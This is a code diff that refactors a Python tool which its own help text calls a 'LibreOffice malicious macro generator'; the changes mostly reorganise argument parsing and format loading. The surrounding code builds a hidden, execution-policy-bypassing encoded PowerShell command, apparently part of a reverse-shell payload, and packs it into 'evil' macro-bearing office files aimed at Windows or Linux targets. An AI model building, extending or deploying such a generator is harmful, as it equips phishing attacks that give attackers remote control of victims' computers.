@@ -1,7 +1,8 @@
 #!/usr/bin/env python3
-import os, os.path as osp
-import sys
+import os
+import os.path as osp
 import shutil
+import sys
 import zipfile
 from tempfile import mkdtemp
 from time import sleep
@@ -30,8 +31,9 @@ $stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()\
     payload = f"powershell.exe -nop -w hidden -ep bypass -enc {enc}"
     return vba, payload
 
-def parse_args():
-    import argparse
+
+def _init_format_opts():
+    from types import MappingProxyType as mappingproxy
     from types import ModuleType
 
     format_opts = {}
@@ -43,18 +45,25 @@ def parse_args():
         if not callable(getattr(m, "macro_generate", None)):
             continue
         format_opts[attr] = m
+    return mappingproxy(format_opts)
+
+
+_FORMAT_OPTS = _init_format_opts()
+
+
+def parse_args():
+    import argparse
 
     parser = argparse.ArgumentParser(
-        prog=prog,
         description="LibreOffice malicious macro generator",
         formatter_class=argparse.ArgumentDefaultsHelpFormatter,
     )
 
     parser.add_argument(
         dest="format",
-        help="output file format: {%(choices)s}",
+        help="output file format: (%(choices)s)",
         metavar="FMT",
-        choices=format_opts,
+        choices=_FORMAT_OPTS,
     )
 
     parser.add_argument(
@@ -77,14 +86,18 @@ def parse_args():
         "--outfile",
         dest="outfile",
         metavar="FILE",
+        help="path to output file",
         default=argparse.SUPPRESS,
     )
 
-    os_kind = parser.add_mutually_exclusive_group(required=False)
+    os_group = parser.add_argument_group(
+        "target options",
+        description="which OS family to generate payload for (default: windows)",
+    )
+    os_kind = os_group.add_mutually_exclusive_group(required=False)
     os_kind.add_argument("--linux", dest="os", const="linux", action="store_const")
     os_kind.add_argument("--windows", dest="os", const="windows", action="store_const")
     parser.set_defaults(os="windows")
-
     return parser.parse_args()
 
 
@@ -107,7 +120,7 @@ def main():
             f"[\x1b[32m+\x1b[0m] creating evil .{args.format} file...",
             file=sys.stderr,
         )
-        macro_generate = getattr(format_opts[args.format], "macro_generate")
+        macro_generate = getattr(_FORMAT_OPTS[args.format], "macro_generate")
         macro_generate(workdir, vbacall, payload)
         outfile = f"outfile.{args.format}"
         with zipfile.ZipFile(outfile, "w") as z:
